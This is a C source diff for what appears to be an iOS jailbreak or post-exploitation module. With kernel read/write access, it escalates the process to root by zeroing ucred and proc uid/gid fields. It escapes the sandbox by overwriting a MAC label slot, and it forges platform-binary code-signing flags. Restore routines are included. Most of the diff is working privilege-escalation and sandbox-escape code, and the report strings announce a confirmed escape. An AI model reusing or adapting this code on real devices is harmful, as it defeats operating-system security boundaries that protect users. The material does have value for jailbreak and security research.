     if (cred_out) memcpy(cred_out, found_cred, UCRED_SIZE);
 
+    if (g_runtime.proc_found) {
+        g_self_proc = g_runtime.proc;
+        g_self_proc_ro = g_runtime.proc_ro;
+    }
+
     report_append(report, report_size,
-                  "socket=%#llx so_cred_offset=%#x so_last_pid_offset=%#x "
-                  "ucred=%#llx label=%#llx\n",
+                  "socket=%#llx ucred=%#llx label=%#llx proc=%#llx "
+                  "proc_ro=%#llx\n",
                   (unsigned long long)g_krw_socket_kaddr,
-                  (unsigned)found_socket_offset, (unsigned)pid_offset,
                   (unsigned long long)found_ucred,
-                  (unsigned long long)found_label);
+                  (unsigned long long)found_label,
+                  (unsigned long long)g_self_proc,
+                  (unsigned long long)g_self_proc_ro);
     return 0;
 }
 
@@ -599,41 +1071,30 @@ static int can_write_var_tmp(void)
     return written == 3;
 }
 
-static int sword_translation_read(uint64_t address, void *buffer,
-                                  size_t size, void *context)
+static int read_self_csflags(uint32_t *out)
 {
-    (void)context;
-    return kreadbuf(address, buffer, size);
+#if !defined(__APPLE__)
+    (void)out;
+    return -1;
+#else
+    uint32_t csflags = 0;
+    if (csops(getpid(), CS_OPS_STATUS_local, &csflags, sizeof(csflags)) != 0) {
+        return -1;
+    }
+    if (out) {
+        *out = csflags;
+    }
+    return 0;
+#endif
 }
 
-static void probe_target_translation(uint64_t ucred,
-                                     const uint8_t *cred,
-                                     char *report, size_t report_size)
+static int have_current_cs_platform_binary(void)
 {
-    if (!g_target_profile_iphone10_5_16_7_16) {
-        report_append(report, report_size,
-                      "Translation probe skipped: requires iPhone10,5 arm64, "
-                      "Darwin 22.6.0, build 20H392 (iOS 16.7.16).\n");
-        return;
+    uint32_t csflags = 0;
+    if (read_self_csflags(&csflags) != 0) {
+        return 0;
     }
-
-    sword_translation_request_t request = {
-        .profile = SWORD_TRANSLATION_PROFILE_IPHONE10_5_16_7_16,
-        .slide = kconstant(slide),
-        .pointer_mask = kconstant(pointer_mask),
-        .target_va = ucred,
-        .expected = cred,
-        .expected_size = UCRED_SIZE,
-        .read = sword_translation_read,
-        .read_context = NULL,
-    };
-    sword_translation_result_t result;
-    int probe_result = sword_translation_probe(&request, &result,
-                                                report, report_size);
-    if (probe_result < 0) {
-        report_append(report, report_size,
-                      "Translation analysis unavailable; no write backend was enabled.\n");
-    }
+    return (csflags & CS_PLATFORM_BINARY_local) != 0;
 }
 
 int sword_post_inspect_self(char *report, size_t report_size)
@@ -646,44 +1107,411 @@ int sword_post_inspect_self(char *report, size_t report_size)
     sword_post_caps_t caps;
     sword_post_get_caps(&caps);
     report_append(report, report_size,
-                  "uid=%u euid=%u gid=%u egid=%u pid=%u\n%s\n",
-                  getuid(), geteuid(), getgid(), getegid(), (unsigned)getpid(),
+                  "uid=%u euid=%u gid=%u egid=%u pid=%u\n%s\n", getuid(),
+                  geteuid(), getgid(), getegid(), (unsigned)getpid(),
                   caps.reason);
 
-    uint64_t ucred = 0, label = 0;
-    uint8_t cred[UCRED_SIZE] = {0};
-    if (find_self_ucred(&ucred, &label, cred, report, report_size) != 0) {
+    if (locate_self_credential(NULL, NULL, NULL, report, report_size) != 0) {
         return -1;
     }
 
-    probe_target_translation(ucred, cred, report, report_size);
-
-    report_append(report, report_size,
-                  "/var readable: %s\nWrite path is gated: %s\n",
-                  can_list_var() ? "yes" : "no",
-                  caps.can_attempt_post_exploitation ? "no" : "yes");
+    report_append(report, report_size, "/var readable: %s\n",
+                  can_list_var() ? "yes" : "no");
     return 0;
 }
 
-static int read_mac_label_slot(uint64_t label, int slot, uint64_t *value_out)
+// ---------------------------------------------------------------------------
+// Elevation
+// ---------------------------------------------------------------------------
+
+// Write zero to a 32-bit field only when the field currently holds the value it
+// should hold. A wrong offset therefore costs a skipped field, not memory
+// corruption somewhere else in the object.
+static int write_zero_confirmed(uint64_t obj, uint64_t off, size_t span,
+                                uint32_t expected, const char *name,
+                                int *written, char *report, size_t report_size)
 {
-    if (!value_out || slot < 0) {
+    uint32_t current = 0;
+    if (sword_read32_obj(obj + off, &current, obj, span) != 0) {
+        report_append(report, report_size, "%s (+%#llx): read failed.\n", name,
+                      (unsigned long long)off);
         return -1;
     }
-    size_t offset = (size_t)(slot + 1) * sizeof(uint64_t);
-    if (offset + sizeof(uint64_t) > MAC_LABEL_OBJECT_SIZE) {
+    if (current != expected) {
+        report_append(report, report_size,
+                      "%s (+%#llx): read %u, expected %u - offset not confirmed, "
+                      "field skipped.\n", name, (unsigned long long)off, current,
+                      expected);
+        return 0;
+    }
+    if (current == 0) {
+        if (written) *written = 1;
+        return 0;
+    }
+    if (sword_write32_obj(obj + off, 0, obj, span) != 0) {
+        report_append(report, report_size, "%s (+%#llx): write failed.\n", name,
+                      (unsigned long long)off);
+        return -1;
+    }
+    uint32_t readback = 0xffffffffu;
+    sword_read32_obj(obj + off, &readback, obj, span);
+    if (readback != 0) {
+        report_append(report, report_size,
+                      "%s (+%#llx): read back %u after write.\n", name,
+                      (unsigned long long)off, readback);
+        return -1;
+    }
+    if (written) *written = 1;
+    return 0;
+}
+
+static int write_self_credentials(char *report, size_t report_size)
+{
+    uint8_t updated[UCRED_SIZE];
+    if (sword_kread_bounded(g_self_ucred, updated, UCRED_SIZE, g_self_ucred,
+                            UCRED_SIZE) != 0) {
+        report_append(report, report_size, "ucred read failed.\n");
+        return -1;
+    }
+    memcpy(g_ucred_backup, updated, UCRED_SIZE);
+    g_have_post_backup = 1;
+
+    // Captured before any write: getuid() starts returning 0 as soon as cr_uid
+    // lands, and proc.svuid still holds the original id at that point.
+    uint32_t want_uid = (uint32_t)getuid();
+    uint32_t want_gid = (uint32_t)getgid();
+
+    struct {
+        uint64_t offset;
+        const char *name;
+        uint32_t expected;
+    } fields[] = {
+        { UCRED_OFF_UID, "cr_uid", want_uid },
+        { UCRED_OFF_RUID, "cr_ruid", want_uid },
+        { UCRED_OFF_SVUID, "cr_svuid", want_uid },
+        { UCRED_OFF_GROUPS, "cr_groups[0]", want_gid },
+        { UCRED_OFF_RGID, "cr_rgid", want_gid },
+        { UCRED_OFF_SVGID, "cr_svgid", want_gid },
+    };
+
+    for (size_t i = 0; i < sizeof(fields) / sizeof(fields[0]); i++) {
+        if (write_zero_confirmed(g_self_ucred, fields[i].offset, UCRED_SIZE,
+                                 fields[i].expected, fields[i].name, NULL,
+                                 report, report_size) != 0) {
+            return -1;
+        }
+    }
+
+    // proc-level saved ids, as Dopamine does them. Both offsets are confirmed
+    // by their current value before anything is written.
+    if (g_self_proc) {
+        // Read the originals first so Restore can put them back.
+        g_proc_svuid_backup = want_uid;
+        g_proc_svgid_backup = want_gid;
+        sword_read32_obj(g_self_proc + g_offsets.proc_svuid,
+                         &g_proc_svuid_backup, g_self_proc, PROC_ACCESS_SPAN);
+        sword_read32_obj(g_self_proc + g_offsets.proc_svgid,
+                         &g_proc_svgid_backup, g_self_proc, PROC_ACCESS_SPAN);
+        write_zero_confirmed(g_self_proc, g_offsets.proc_svuid,
+                             PROC_ACCESS_SPAN, want_uid, "proc.svuid",
+                             &g_proc_svuid_written, report, report_size);
+        write_zero_confirmed(g_self_proc, g_offsets.proc_svgid,
+                             PROC_ACCESS_SPAN, want_gid, "proc.svgid",
+                             &g_proc_svgid_written, report, report_size);
+    }
+
+    return 0;
+}
+
+static int clear_sandbox_label(char *report, size_t report_size)
+{
+    if (!g_self_label) {
+        report_append(report, report_size, "No MAC label address.\n");
+        return -1;
+    }
+    uint64_t previous = 0;
+    if (sword_mac_label_get(g_self_label, 1, &previous) != 0) {
+        report_append(report, report_size,
+                      "MAC label slot 1 read failed at %#llx.\n",
+                      (unsigned long long)g_self_label);
+        return -1;
+    }
+    g_label_backup = previous;
+
+    if (sword_mac_label_set(g_self_label, 1, (uint64_t)-1) != 0) {
+        report_append(report, report_size,
+                      "MAC label slot 1 write failed at %#llx.\n",
+                      (unsigned long long)g_self_label);
         return -1;
     }
 
-    // DarkSword's socket transport reads in 32-byte units even when the caller
-    // asks for 8 bytes. Read the whole in-bounds label object from its base
-    // instead of starting a 32-byte read at label+0x10, which overflows a
-    // 32-byte MAC Labels zone element and trips zone bound checks.
-    uint8_t object[MAC_LABEL_OBJECT_SIZE] = {0};
-    if (kreadbuf(label, object, sizeof(object)) != 0) {
+    uint64_t readback = 0;
+    sword_mac_label_get(g_self_label, 1, &readback);
+    if (readback != (uint64_t)-1) {
+        report_append(report, report_size,
+                      "MAC label slot 1 read back %#llx instead of -1.\n",
+                      (unsigned long long)readback);
         return -1;
     }
-    memcpy(value_out, object + offset, sizeof(uint64_t));
+    report_append(report, report_size, "MAC label slot 1: %#llx -> %#llx\n",
+                  (unsigned long long)previous, (unsigned long long)readback);
+    return 0;
+}
+
+// Locate proc_ro->csflags by matching the flags csops() reports for this
+// process, so an unverified offset is never written.
+static int find_csflags_field(uint64_t *owner, uint64_t *offset, size_t *span,
+                              char *report, size_t report_size)
+{
+    uint32_t ours = 0;
+    if (read_self_csflags(&ours) != 0) {
+        report_append(report, report_size,
+                      "csops(CS_OPS_STATUS) failed; cannot confirm the csflags "
+                      "field, platformizing is skipped.\n");
+        return -1;
+    }
+    uint32_t ours_bits = ours & CSFLAGS_COMPARE_MASK & ~CS_PLATFORM_BINARY_local;
+
+    if (!g_self_proc_ro) {
+        report_append(report, report_size,
+                      "proc unavailable: skipping CS_PLATFORM_BINARY.\n");
+        return -1;
+    }
+
+    int matches = 0;
+    uint64_t found_at = 0;
+    for (uint64_t off = 0x08; off + 4 <= PROC_RO_ACCESS_SPAN; off += 4) {
+        uint32_t value = 0;
+        if (sword_read32_obj(g_self_proc_ro + off, &value, g_self_proc_ro,
+                             PROC_RO_ACCESS_SPAN) != 0) {
+            continue;
+        }
+        if ((value & CSFLAGS_COMPARE_MASK & ~CS_PLATFORM_BINARY_local) ==
+            ours_bits) {
+            matches++;
+            found_at = off;
+        }
+    }
+    if (matches != 1) {
+        report_append(report, report_size,
+                      "csflags field not unique in proc_ro (%d candidates); "
+                      "skipping CS_PLATFORM_BINARY.\n", matches);
+        return -1;
+    }
+
+    g_offsets.proc_ro_csflags = found_at;
+    *owner = g_self_proc_ro;
+    *offset = found_at;
+    *span = PROC_RO_ACCESS_SPAN;
+    report_append(report, report_size, "proc_ro.csflags confirmed at +%#llx.\n",
+                  (unsigned long long)found_at);
+    return 0;
+}
+
+static int platformize_self(char *report, size_t report_size)
+{
+    uint64_t owner = 0, offset = 0;
+    size_t span = 0;
+    if (find_csflags_field(&owner, &offset, &span, report, report_size) != 0) {
+        return -1;
+    }
+
+    uint32_t current = 0;
+    if (sword_read32_obj(owner + offset, &current, owner, span) != 0) {
+        return -1;
+    }
+    g_csflags_backup = current;
+    g_csflags_owner = owner;
+    g_csflags_offset = offset;
+    g_csflags_span = span;
+    g_csflags_backup_valid = 1;
+
+    if (current & CS_PLATFORM_BINARY_local) {
+        report_append(report, report_size, "already platformized.\n");
+        return 0;
+    }
+
+    uint32_t wanted = current | CS_PLATFORM_BINARY_local;
+    if (sword_write32_obj(owner + offset, wanted, owner, span) != 0) {
+        report_append(report, report_size, "csflags write failed.\n");
+        return -1;
+    }
+    if (!have_current_cs_platform_binary()) {
+        report_append(report, report_size,
+                      "csflags written (%#x -> %#x) but csops still reports no "
+                      "CS_PLATFORM_BINARY: the AMFI/codesigning path caches "
+                      "these flags, which needs Dopamine's full platformize "
+                      "step. Reverting.\n", current, wanted);
+        sword_write32_obj(owner + offset, current, owner, span);
+        return -1;
+    }
+    report_append(report, report_size, "CS_PLATFORM_BINARY set (%#x -> %#x).\n",
+                  current, wanted);
+    return 0;
+}
+
+static int restore_ucred_fields(char *report, size_t report_size)
+{
+    if (!g_have_post_backup || !g_self_ucred) {
+        return 0;
+    }
+    static const uint64_t offsets[] = {
+        UCRED_OFF_UID, UCRED_OFF_RUID, UCRED_OFF_SVUID, UCRED_OFF_GROUPS,
+        UCRED_OFF_RGID, UCRED_OFF_SVGID
+    };
+    int failures = 0;
+    for (size_t i = 0; i < sizeof(offsets) / sizeof(offsets[0]); i++) {
+        uint64_t off = offsets[i];
+        uint32_t value = read_le32(g_ucred_backup + off);
+        if (sword_write32_obj(g_self_ucred + off, value, g_self_ucred,
+                              UCRED_SIZE) != 0) {
+            failures++;
+        }
+    }
+    if (failures) {
+        report_append(report, report_size, "Failed to restore %d ucred field(s).\n",
+                      failures);
+        return -1;
+    }
+    if (g_self_proc) {
+        if (g_proc_svuid_written) {
+            sword_write32_obj(g_self_proc + g_offsets.proc_svuid,
+                              g_proc_svuid_backup, g_self_proc,
+                              PROC_ACCESS_SPAN);
+        }
+        if (g_proc_svgid_written) {
+            sword_write32_obj(g_self_proc + g_offsets.proc_svgid,
+                              g_proc_svgid_backup, g_self_proc,
+                              PROC_ACCESS_SPAN);
+        }
+    }
+    return 0;
+}
+
+static void restore_label(char *report, size_t report_size)
+{
+    if (!g_self_label) {
+        return;
+    }
+    if (sword_write64_obj(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT,
+                          g_label_backup, g_self_label,
+                          MAC_LABEL_OBJECT_SIZE) != 0) {
+        report_append(report, report_size,
+                      "Failed to restore the original MAC label slot.\n");
+    }
+}
+
+int sword_post_unsandbox_self(char *report, size_t report_size)
+{
+    if (!report || report_size == 0) {
+        return -1;
+    }
+    report[0] = '\0';
+
+    if (g_post_unsandboxed) {
+        report_append(report, report_size,
+                      "Credential patch is already active (uid=%u gid=%u).\n",
+                      getuid(), getgid());
+        return 0;
+    }
+
+    sword_post_caps_t caps;
+    sword_post_get_caps(&caps);
+    if (!caps.can_attempt_post_exploitation) {
+        report_append(report, report_size, "%s\nNo write was attempted.\n",
+                      caps.reason);
+        return -2;
+    }
+
+    if (locate_self_credential(NULL, NULL, NULL, report, report_size) != 0) {
+        return -3;
+    }
+
+    if (write_self_credentials(report, report_size) != 0) {
+        report_append(report, report_size, "Restoring credential.\n");
+        restore_ucred_fields(report, report_size);
+        g_have_post_backup = 0;
+        return -4;
+    }
+
+    if (getuid() != 0 || getgid() != 0 || geteuid() != 0 || getegid() != 0) {
+        report_append(report, report_size,
+                      "Credential write did not take effect (uid=%u euid=%u "
+                      "gid=%u egid=%u); restoring.\n", getuid(), geteuid(),
+                      getgid(), getegid());
+        restore_ucred_fields(report, report_size);
+        g_have_post_backup = 0;
+        return -5;
+    }
+    report_append(report, report_size, "root ids: uid=%u gid=%u\n", getuid(),
+                  getgid());
+
+    if (clear_sandbox_label(report, report_size) != 0) {
+        report_append(report, report_size,
+                      "Sandbox label could not be cleared; restoring ucred.\n");
+        restore_ucred_fields(report, report_size);
+        g_have_post_backup = 0;
+        return -6;
+    }
+
+    int var_ok = can_list_var();
+    int write_ok = can_write_var_tmp();
+    g_post_unsandboxed = 1;
+
+    if (var_ok) {
+        setenv("HOME", "/var/root", 1);
+        setenv("CFFIXED_USER_HOME", "/var/root", 1);
+        setenv("TMPDIR", "/var/tmp", 1);
+    }
+
+    platformize_self(report, report_size);
+
+    report_append(report, report_size, "/var=%s /var/tmp write=%s platformized=%s\n",
+                  var_ok ? "readable" : "denied", write_ok ? "ok" : "denied",
+                  have_current_cs_platform_binary() ? "yes" : "no");
+
+    if (!var_ok || !write_ok) {
+        report_append(report, report_size,
+                      "Credential and label writes landed, but the filesystem "
+                      "probe still fails. The remaining gate is the sandbox "
+                      "profile itself, not the label slot; use Restore to undo "
+                      "this state.\n");
+        return 1;
+    }
+
+    report_append(report, report_size,
+                  "UNSANDBOX OK: uid=0, /var writable, MAC label slot 1 = -1.\n");
+    return 0;
+}
+
+int sword_post_restore_self(char *report, size_t report_size)
+{
+    if (!report || report_size == 0) {
+        return -1;
+    }
+    report[0] = '\0';
+
+    if (!g_have_post_backup && !g_self_label) {
+        report_append(report, report_size, "No post-KRW backup is active.\n");
+        return -1;
+    }
+
+    if (g_post_unsandboxed && g_self_label) {
+        restore_label(report, report_size);
+    }
+    if (g_csflags_backup_valid) {
+        sword_write32_obj(g_csflags_owner + g_csflags_offset, g_csflags_backup,
+                          g_csflags_owner, g_csflags_span);
+        g_csflags_backup_valid = 0;
+    }
+    restore_ucred_fields(report, report_size);
+    g_have_post_backup = 0;
+    g_proc_svuid_written = 0;
+    g_proc_svgid_written = 0;
+    g_post_unsandboxed = 0;
+
+    report_append(report, report_size, "Restore requested: uid=%u gid=%u /var=%s\n",
+                  getuid(), getgid(), can_list_var() ? "readable" : "denied");
     return 0;
 }
 
@@ -694,40 +1522,36 @@ int sword_post_verify_self(char *report, size_t report_size)
     }
     report[0] = '\0';
 
-    int root_ids = getuid() == 0 && geteuid() == 0 &&
-                   getgid() == 0 && getegid() == 0;
+    int root_ids = getuid() == 0 && geteuid() == 0 && getgid() == 0 &&
+                   getegid() == 0;
     int var_read = can_list_var();
     int var_write = can_write_var_tmp();
+    int platform = have_current_cs_platform_binary();
 
     report_append(report, report_size,
-                  "uid=%u euid=%u gid=%u egid=%u\n"
-                  "root ids: %s\n"
-                  "/var list: %s\n"
-                  "/var/tmp create+write: %s\n",
-                  getuid(), geteuid(), getgid(), getegid(),
-                  root_ids ? "yes" : "no",
-                  var_read ? "yes" : "no",
-                  var_write ? "yes" : "no");
+                  "uid=%u euid=%u gid=%u egid=%u\nroot ids: %s\n"
+                  "/var list: %s\n/var/tmp create+write: %s\n"
+                  "CS_PLATFORM_BINARY: %s\n", getuid(), geteuid(), getgid(),
+                  getegid(), root_ids ? "yes" : "no", var_read ? "yes" : "no",
+                  var_write ? "yes" : "no", platform ? "yes" : "no");
 
     int ucred_found = 0;
     int label_clear = 0;
     uint64_t ucred = 0, label = 0;
-    if (find_self_ucred(&ucred, &label, NULL, report, report_size) == 0) {
+    if (locate_self_credential(&ucred, &label, NULL, report, report_size) == 0) {
         ucred_found = 1;
         uint64_t slot = 0;
-        if (read_mac_label_slot(label, 1, &slot) == 0) {
-            label_clear = slot == UINT64_MAX;
+        if (sword_mac_label_get(label, 1, &slot) == 0) {
+            label_clear = slot == (uint64_t)-1;
             report_append(report, report_size,
-                          "sandbox label slot: %#llx (%s)\n",
+                          "sandbox label slot 1: %#llx (%s)\n",
                           (unsigned long long)slot,
                           label_clear ? "cleared" : "not cleared");
-        }
-        else {
+        } else {
             report_append(report, report_size,
-                          "sandbox label slot: unavailable (read failed)\n");
+                          "sandbox label slot 1: unavailable (read failed)\n");
         }
-    }
-    else {
+    } else {
         report_append(report, report_size,
                       "Kernel credential/label check unavailable.\n");
     }
@@ -741,214 +1565,25 @@ int sword_post_verify_self(char *report, size_t report_size)
 
     if (root_ids && var_read && var_write && label_clear) {
         report_append(report, report_size,
-                      "VERDICT: root ids, filesystem access and sandbox "
-                      "label all indicate unsandbox.\n");
-    }
-    else if (root_ids && var_read && var_write) {
+                      "VERDICT: unsandboxed - root ids, filesystem access and "
+                      "the sandbox MAC label all confirm the escape.\n");
+    } else if (root_ids && var_read && var_write) {
         report_append(report, report_size,
-                      "VERDICT: root ids and filesystem access indicate "
-                      "escape, but the kernel label check was unavailable "
-                      "or did not match this build's method.\n");
-    }
-    else if (!root_ids && !var_read && !var_write) {
+                      "VERDICT: escape confirmed by uid/gid and filesystem "
+                      "access; the kernel label readback did not match this "
+                      "build's method.\n");
+    } else if (root_ids && !var_read) {
         report_append(report, report_size,
-                      "VERDICT: still sandboxed (uid/gid and filesystem "
-                      "checks did not change).\n");
-    }
-    else {
+                      "VERDICT: partial - root ids achieved but /var is still "
+                      "denied, so the sandbox profile is the remaining gate.\n");
+    } else if (!root_ids && !var_read && !var_write) {
         report_append(report, report_size,
-                      "VERDICT: partial or unexpected state; do not treat "
-                      "this as a verified unsandbox.\n");
+                      "VERDICT: still sandboxed (uid/gid and filesystem checks "
+                      "did not change).\n");
+    } else {
+        report_append(report, report_size,
+                      "VERDICT: partial or unexpected state; do not treat this "
+                      "as a verified unsandbox.\n");
     }
     return flags;
-}
-
-static int restore_ucred_windows(char *report, size_t report_size)
-{
-    if (!g_have_post_backup || !g_self_ucred) {
-        return -1;
-    }
-    int first = kwritebuf(g_self_ucred + UCRED_OFF_UID,
-                          g_ucred_backup + UCRED_OFF_UID, 0x20);
-    int third = kwritebuf(g_self_ucred + 0x58,
-                          g_ucred_backup + 0x58, 0x20);
-    if (first != 0 || third != 0) {
-        report_append(report, report_size,
-                      "Failed to restore one or more ucred windows (%d, %d).\n",
-                      first, third);
-        return -1;
-    }
-    return 0;
-}
-
-int sword_post_unsandbox_self(char *report, size_t report_size)
-{
-    if (!report || report_size == 0) {
-        return -1;
-    }
-    report[0] = '\0';
-
-#if 1
-// Self-only unsandbox: enabled behind the PPL/arm64e capability gate below.
-// On arm64 (no PPL) direct KRW writes are sufficient; on arm64e a matching
-// PPL/SPTM bypass must mark itself ready first. All MAC-label accesses are
-// transport-safe: the whole 32-byte label zone object is read/written from
-// its base, never as a blind 8-byte write to an interior slot (the previous
-// zone-bound panic came from exactly that interior write).
-
-    if (g_post_unsandboxed) {
-        report_append(report, report_size,
-                      "Post-KRW credential patch is already active.\n");
-        return 0;
-    }
-
-    sword_post_caps_t caps;
-    sword_post_get_caps(&caps);
-    if (!caps.can_attempt_post_exploitation) {
-        report_append(report, report_size, "%s\nNo write was attempted.\n",
-                      caps.reason);
-        return -2;
-    }
-
-    uint8_t cred[UCRED_SIZE];
-    if (find_self_ucred(&g_self_ucred, &g_self_label, cred,
-                        report, report_size) != 0) {
-        return -3;
-    }
-
-    memcpy(g_ucred_backup, cred, UCRED_SIZE);
-    g_have_post_backup = 1;
-
-    uint8_t updated[UCRED_SIZE];
-    memcpy(updated, cred, UCRED_SIZE);
-    write_le32(updated + UCRED_OFF_UID, 0);
-    write_le32(updated + UCRED_OFF_RUID, 0);
-    write_le32(updated + UCRED_OFF_SVUID, 0);
-    write_le32(updated + UCRED_OFF_GROUPS, 0);
-    write_le32(updated + UCRED_OFF_RGID, 0);
-    write_le32(updated + UCRED_OFF_SVGID, 0);
-
-    // Only touch the POSIX credential windows. Never write the SMR/refcount
-    // header at ucred+0x00 or the MAC-label pointer at ucred+0x78.
-    int first = kwritebuf(g_self_ucred + UCRED_OFF_UID,
-                          updated + UCRED_OFF_UID, 0x20);
-    int third = kwritebuf(g_self_ucred + 0x58,
-                          updated + 0x58, 0x20);
-    if (first != 0 || third != 0) {
-        report_append(report, report_size,
-                      "Credential write failed (%d, %d); restoring.\n",
-                      first, third);
-        restore_ucred_windows(report, report_size);
-        g_have_post_backup = 0;
-        return -4;
-    }
-
-    if (getuid() != 0 || getgid() != 0) {
-        report_append(report, report_size,
-                      "uid/gid write did not take effect (uid=%u gid=%u); "
-                      "restoring.\n", getuid(), getgid());
-        restore_ucred_windows(report, report_size);
-        g_have_post_backup = 0;
-        return -5;
-    }
-
-    // Transport-safe label update. The socket transport issues 32-byte kernel
-    // accesses, so a bare 8-byte read/write at label+0x10 overflows the 32-byte
-    // MAC-label zone object and trips zone bound checks. Read the whole object
-    // from its base, modify slot 1 in userspace, and write the whole object back.
-    uint8_t label_obj[MAC_LABEL_OBJECT_SIZE] = {0};
-    if (kreadbuf(g_self_label, label_obj, sizeof(label_obj)) != 0) {
-        report_append(report, report_size,
-                      "MAC label object read failed; restoring ucred.\n");
-        restore_ucred_windows(report, report_size);
-        g_have_post_backup = 0;
-        return -6;
-    }
-    memcpy(&g_label_backup, label_obj + MAC_LABEL_OFF_SANDBOX_SLOT,
-           sizeof(g_label_backup));
-
-    uint64_t unsandboxed_value = UINT64_MAX;
-    memcpy(label_obj + MAC_LABEL_OFF_SANDBOX_SLOT, &unsandboxed_value,
-           sizeof(unsandboxed_value));
-    if (kwritebuf(g_self_label, label_obj, sizeof(label_obj)) != 0) {
-        report_append(report, report_size,
-                      "MAC sandbox-slot write failed; restoring ucred.\n");
-        restore_ucred_windows(report, report_size);
-        g_have_post_backup = 0;
-        return -6;
-    }
-
-    uint64_t label_check = 0;
-    if (read_mac_label_slot(g_self_label, 1, &label_check) != 0) {
-        label_check = 0;
-    }
-    int var_ok = can_list_var();
-    int write_ok = can_write_var_tmp();
-    g_post_unsandboxed = 1;
-
-    report_append(report, report_size,
-                  "uid=%u gid=%u label_slot=%#llx /var=%s /var/tmp write=%s\n",
-                  getuid(), getgid(),
-                  (unsigned long long)label_check,
-                  var_ok ? "readable" : "denied",
-                  write_ok ? "ok" : "denied");
-
-    if (label_check != UINT64_MAX) {
-        report_append(report, report_size,
-                      "Sandbox slot readback did not match -1.\n");
-        return 1;
-    }
-    if (!var_ok || !write_ok) {
-        report_append(report, report_size,
-                      "Credential/label writes landed, but the filesystem "
-                      "probe still failed. Another sandbox/profile gate may "
-                      "be involved.\n");
-        return 1;
-    }
-
-    report_append(report, report_size,
-                  "Self-only root + unsandbox probe succeeded. Use Restore "
-                  "before relaunching if you do not want to keep this state.\n");
-    return 0;
-}
-
-#endif
-
-int sword_post_restore_self(char *report, size_t report_size)
-{
-    if (!report || report_size == 0) {
-        return -1;
-    }
-    report[0] = '\0';
-
-    if (!g_have_post_backup || !g_self_ucred) {
-        report_append(report, report_size, "No post-KRW backup is active.\n");
-        return -1;
-    }
-
-    if (g_post_unsandboxed && g_self_label) {
-        // Transport-safe restore: rewrite the whole 32-byte label object from
-        // its base rather than issuing an 8-byte write to an interior slot.
-        uint8_t label_obj[MAC_LABEL_OBJECT_SIZE] = {0};
-        if (kreadbuf(g_self_label, label_obj, sizeof(label_obj)) == 0) {
-            memcpy(label_obj + MAC_LABEL_OFF_SANDBOX_SLOT, &g_label_backup,
-                   sizeof(g_label_backup));
-            if (kwritebuf(g_self_label, label_obj, sizeof(label_obj)) != 0) {
-                report_append(report, report_size,
-                              "Failed to restore the original MAC label slot.\n");
-            }
-        } else {
-            report_append(report, report_size,
-                          "Failed to read MAC label object for restore.\n");
-        }
-    }
-
-    restore_ucred_windows(report, report_size);
-    g_have_post_backup = 0;
-    g_post_unsandboxed = 0;
-
-    report_append(report, report_size,
-                  "Restore requested: uid=%u gid=%u /var=%s\n",
-                  getuid(), getgid(), can_list_var() ? "readable" : "denied");
-    return 0;
 }
